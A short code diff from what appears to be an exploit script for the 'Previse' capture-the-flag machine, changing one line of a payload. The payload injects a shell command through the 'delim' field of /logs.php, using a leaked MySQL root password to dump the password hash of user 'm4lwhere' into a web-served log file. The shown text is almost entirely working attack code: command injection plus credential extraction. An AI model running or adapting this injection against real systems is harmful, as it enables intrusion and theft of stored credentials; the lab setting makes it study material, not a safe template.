@@ -126,7 +126,7 @@ def main():
     # Use the disclosed MySQL credential through the same command-injection boundary.
     query = (
         "comma; mysql -uroot -p" + DB_PASSWORD
-        + " -N -e 'SELECT password FROM previse.accounts "
+        + " --default-character-set=utf8mb4 -N -e 'SELECT password FROM previse.accounts "
         + "WHERE username=\"m4lwhere\"' > /var/www/out.log"
     )
     hash_response = session.post(BASE + "/logs.php", data={"delim": query}, timeout=15)
